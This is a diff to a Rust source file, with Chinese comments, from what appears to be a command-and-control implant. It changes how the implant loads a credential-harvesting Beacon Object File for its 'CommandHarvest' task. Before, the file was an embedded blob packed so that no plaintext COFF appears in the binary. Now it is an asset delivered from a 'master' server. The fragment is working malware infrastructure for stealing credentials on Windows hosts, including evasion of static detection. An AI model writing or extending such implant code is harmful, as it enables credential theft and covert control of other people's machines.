@@ -34,13 +34,10 @@ pub(super) struct HarvestRoots {
 
 /// 2580 凭据采集 BOF 的 COFF 目标文件，编译自 `bofs/harvest/harvest.c`。
 ///
-/// 只在 Windows 上参与编译：非 Windows 构建没有 BOF 加载器。
-#[cfg(windows)]
-const HARVEST_BOF_PACKED: &[u8] = include_bytes!(concat!(env!("OUT_DIR"), "/harvest.o.obf"));
-/// 打包态目标文件；首次使用时解包并缓存，产物里不出现 COFF 明文。
-#[cfg(windows)]
+/// 仅测试构建直接读取 `.o` 校验 COFF 头；生产构建从 master 下发的资产缓存取。
+#[cfg(test)]
 static HARVEST_BOF_OBJECT: std::sync::LazyLock<Vec<u8>> =
-    std::sync::LazyLock::new(|| crate::bof_blob::unpack(HARVEST_BOF_PACKED));
+    std::sync::LazyLock::new(|| include_bytes!("../../bofs/harvest/harvest.o").to_vec());
 
 /// 处理一条 `CommandHarvest`（2580）任务。
 ///
@@ -72,7 +69,14 @@ pub(super) fn handle_harvest(payload: &[u8], request_id: u32) -> DispatchResult 
 #[cfg(windows)]
 fn run_harvest_bof(request_id: u32) -> DispatchResult {
     // Harvest 无入参，给空 slice；BOF 侧 `go(args, len)` 明确忽略两者。
-    match run_once(&HARVEST_BOF_OBJECT, &[], request_id) {
+    let object = match super::asset::object("harvest") {
+        Ok(object) => object,
+        Err(message) => {
+            warn!(%message, "Harvest: BOF asset unavailable");
+            return error_output_response(&format!("Harvest: BOF asset unavailable: {message}"));
+        }
+    };
+    match run_once(&object, &[], request_id) {
         Ok(chunks) => DispatchResult::MultiRespond(
             chunks
                 .into_iter()
